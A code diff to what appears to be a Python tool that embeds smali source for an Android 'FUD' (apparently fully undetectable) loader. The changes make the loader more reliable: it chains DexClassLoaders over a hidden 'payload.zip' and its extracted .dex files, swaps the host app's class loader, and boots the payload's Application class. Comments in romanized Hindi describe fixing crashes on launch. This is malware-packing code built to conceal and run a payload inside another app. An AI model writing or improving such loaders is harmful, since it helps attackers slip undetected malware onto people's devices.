@@ -176,6 +176,7 @@ LOADER_SMALI = r'''.class public Lcom/fud/loader/Loader;
     move-result-object v0
     invoke-virtual {v0}, Ljava/lang/Class;->newInstance()Ljava/lang/Object;
     move-result-object v1
+    :try_start_1
     const-string v2, "attachBaseContext"
     const/4 v3, 0x1
     new-array v3, v3, [Ljava/lang/Class;
@@ -191,23 +192,20 @@ LOADER_SMALI = r'''.class public Lcom/fud/loader/Loader;
     const/4 v4, 0x0
     aput-object p0, v3, v4
     invoke-virtual {v2, v1, v3}, Ljava/lang/reflect/Method;->invoke(Ljava/lang/Object;[Ljava/lang/Object;)Ljava/lang/Object;
-    const-string v2, "onCreate"
-    const/4 v3, 0x0
-    new-array v3, v3, [Ljava/lang/Class;
-    invoke-virtual {v0, v2, v3}, Ljava/lang/Class;->getDeclaredMethod(Ljava/lang/String;[Ljava/lang/Class;)Ljava/lang/reflect/Method;
-    move-result-object v2
-    const/4 v3, 0x1
-    invoke-virtual {v2, v3}, Ljava/lang/reflect/AccessibleObject;->setAccessible(Z)V
-    const/4 v3, 0x0
-    new-array v3, v3, [Ljava/lang/Object;
-    const/4 v4, 0x0
-    invoke-virtual {v2, v1, v3}, Ljava/lang/reflect/Method;->invoke(Ljava/lang/Object;[Ljava/lang/Object;)Ljava/lang/Object;
+    :try_end_1
+    goto :do_oncreate
+    :catch_1
+    move-exception v2
+    :do_oncreate
+    check-cast v1, Landroid/app/Application;
+    invoke-virtual {v1}, Landroid/app/Application;->onCreate()V
     :try_end_0
     return-void
     :catch_0
     move-exception v0
     return-void
     .catch Ljava/lang/Throwable; {:try_start_0 .. :try_end_0} :catch_0
+    .catch Ljava/lang/Throwable; {:try_start_1 .. :try_end_1} :catch_1
 .end method
 
 .method public static loadTemplateNative(Landroid/content/Context;Ljava/lang/String;Ljava/lang/String;)V
@@ -309,8 +307,10 @@ LOADER_SMALI = r'''.class public Lcom/fud/loader/Loader;
     invoke-virtual {v6}, Ljava/util/zip/ZipFile;->close()V
     invoke-virtual {p0}, Landroid/content/Context;->getClassLoader()Ljava/lang/ClassLoader;
     move-result-object v11
-    # Poori payload.zip ko ek hi DexClassLoader se load karo (ART zip ke saare .dex uthata hai,
-    # alag-alag .dex chain karne par kuch dex loaders fail ho jate the aur app open hote hi band hota tha)
+    # Pehle payload.zip ka ek DexClassLoader (parent), phir har extracted .dex ka chain loader upar.
+    # Dono raste parent-first delegation se जुड़े hain — jo dex jahan mile, class wahi se load hogi.
+    invoke-virtual {v8}, Ljava/util/ArrayList;->iterator()Ljava/util/Iterator;
+    move-result-object v6
     new-instance v0, Ljava/lang/StringBuilder;
     invoke-direct {v0}, Ljava/lang/StringBuilder;-><init>()V
     invoke-virtual {v0, v7}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
@@ -318,10 +318,24 @@ LOADER_SMALI = r'''.class public Lcom/fud/loader/Loader;
     const-string v1, "/payload.zip"
     invoke-virtual {v0, v1}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
     move-result-object v0
+    invoke-virtual {v0}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+    move-result-object v0
     const/4 v1, 0x0
     new-instance v2, Ldalvik/system/DexClassLoader;
     invoke-direct {v2, v0, v7, v1, v11}, Ldalvik/system/DexClassLoader;-><init>(Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;Ljava/lang/ClassLoader;)V
     move-object v11, v2
+    :chain_loop
+    invoke-interface {v6}, Ljava/util/Iterator;->hasNext()Z
+    move-result v0
+    if-eqz v0, :chain_done
+    invoke-interface {v6}, Ljava/util/Iterator;->next()Ljava/lang/Object;
+    move-result-object v0
+    check-cast v0, Ljava/lang/String;
+    const/4 v1, 0x0
+    new-instance v2, Ldalvik/system/DexClassLoader;
+    invoke-direct {v2, v0, v7, v1, v11}, Ldalvik/system/DexClassLoader;-><init>(Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;Ljava/lang/ClassLoader;)V
+    move-object v11, v2
+    goto :chain_loop
     :chain_done
     invoke-static {p0, v11}, Lcom/fud/loader/Loader;->swapClassLoader(Landroid/content/Context;Ljava/lang/ClassLoader;)V
     invoke-static {p0, v11, p1}, Lcom/fud/loader/Loader;->initPayloadApp(Landroid/content/Context;Ljava/lang/ClassLoader;Ljava/lang/String;)V
